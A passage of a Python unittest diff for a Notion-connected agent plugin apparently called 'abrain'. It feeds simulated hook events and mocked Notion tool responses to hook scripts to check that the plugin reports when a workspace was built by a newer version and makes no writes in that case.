+        source = self.company["databases"]["Projects"]["data_source_id"]
+        text = json.dumps({"results": [{"url": "https://app.notion.com/p/%s" % page.replace("-", ""), "Name": "Shop"}], "has_more": False})
+        for script, payload in (("observe.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-query-data-sources" % COMPANY,
+                                                "tool_input": {"data": {"mode": "rows", "data_source_url": "collection://%s" % source}}, "tool_response": as_mcp(text)}),
+                                ("observe.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-update-page" % COMPANY,
+                                                "tool_input": {"page_id": page, "command": "update_properties", "properties": {"Status": "Superseded"}},
+                                                "tool_response": as_mcp(json.dumps({"page_id": page}))}),
+                                ("observe.py", {"hook_event_name": "PostToolUse", "tool_name": "Skill", "tool_input": {"skill": "abrain:ingest"}}),
+                                ("prompt.py", {"hook_event_name": "UserPromptSubmit", "prompt": "Where does the shop stand?"}),
+                                ("reply.py", {"hook_event_name": "Stop", "last_assistant_message": "The shop is open."})):
+            with self.subTest(script=script, tool=payload.get("tool_name")):
+                proc = hookrun.run(HOOKS / script, json.dumps(dict(payload, session_id=self.session_id, cwd=str(self.project))), self.env())
+                self.assertEqual(proc.returncode, 0, proc.stderr)
+                self.assertNotIn("does not declare", proc.stdout + proc.stderr)
+
+    def test_connect_says_it_once_and_what_comes_first(self):
+        for modules, version in ((self.later["modules"], self.NEXT), (self.company["modules"], self.NEXT)):
+            with self.subTest(modules):
+                self.session_id = "newer-" + os.urandom(4).hex()
+                settings = dict(settings_for(self.company), pack_version=version, modules=modules)
+                page, registry = new_id("5e5e"), self.company["databases"]["Agents registry"]["data_source_id"]
+                self.typed("connect", "--connection %s" % COMPANY)
+                self.tool(COMPANY, "notion-get-self", {}, json.dumps({"workspace": {"id": WORKSPACE_ID, "name": "Example"}, "user": {"id": OWNER, "name": "Owner", "type": "person"}}))
+                read = self.hook("command.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-fetch" % COMPANY,
+                                                "tool_input": {"id": page}, "tool_response": settings_page(settings, page)})
+                self.said(read)
+                self.assertNotIn("The settings page is incomplete", read)
+                bound = self.tool(COMPANY, "notion-query-data-sources", {"data": {"mode": "rows", "data_source_url": "collection://%s" % registry}},
+                                  json.dumps({"results": [], "has_more": False}))
+                self.assertIn("written to", bound)
+                self.said(bound)
+
+    def test_the_doctor_says_it_and_never_sends_to_the_build(self):
+        self.write_binding(self.later)
+        self.said(self.typed("doctor"))
+        out = self.tool(COMPANY, "notion-get-self", {}, json.dumps({"workspace": {"id": WORKSPACE_ID, "name": "Example"}, "user": {"id": OWNER, "name": "Owner", "type": "person"}}))
+        self.said(out)
+        self.write_binding(self.company)  # this Mac was bound before the admin's upgrade: the settings page alone says it
+        self.typed("doctor")
+        page = self.company["pages"]["settings"]["page_id"]
+        out = self.hook("command.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-fetch" % COMPANY, "tool_input": {"id": page},
+                                       "tool_response": settings_page(dict(settings_for(self.company), pack_version=self.NEXT), page)})
+        self.said(out)
+        for wrong in ("typed again brings the workspace to it", "the binding is stale, /abrain:connect rebuilds it"):
+            self.assertNotIn(wrong, out)
+
+    def test_the_two_commands_report_it_first(self):
+        for name, words in (("connect", "A workspace a note says was built by a newer abrain comes first"), ("doctor", "- **A workspace newer than this Mac's plugin**")):
+            end = (ROOT / "skills" / name / "SKILL.md").read_text(encoding="utf-8").split("## End", 1)[1]
+            self.assertIn(words, end[:400], name)
+
+    def test_any_other_command_ends_on_the_same_words(self):
+        self.write_binding(self.later)
+        self.git_repo("git@github.com:example-org/some-repo.git")
+        out = self.typed("setup", "--connection %s" % COMPANY)
+        self.said(out)
+        self.assertIn("Nothing was written", out)
+
+    def test_an_older_plugin_does_not_bring_the_workspace_back(self):
+        """A build or a module typed on such a Mac would write its own, earlier pack on the settings page: it stops before any write."""
+        self.write_binding(self.company)
+        for command in ("build-workspace --pack company --connection %s --perimeter \"%s\"" % (COMPANY, PERIMETER), "module crm on --connection %s" % COMPANY):
+            for modules in (self.company["modules"], self.later["modules"]):
+                with self.subTest(command=command[:6], modules=len(modules)):
+                    self.session_id = "newer-" + os.urandom(4).hex()
+                    self.typed(*command.split(" ", 1))
+                    page = self.company["pages"]["settings"]["page_id"]
+                    out = self.hook("command.py", {"hook_event_name": "PostToolUse", "tool_name": "mcp__%s__notion-fetch" % COMPANY, "tool_input": {"id": page},
+                                                   "tool_response": settings_page(dict(settings_for(self.company), pack_version=self.NEXT, modules=modules), page)})
+                    self.said(out)
+                    self.assertNotIn("Next:", out)
+                    self.assertIn("Nothing was written", out)
 
 
 class TestGuardAgreesWithThePlans(unittest.TestCase):
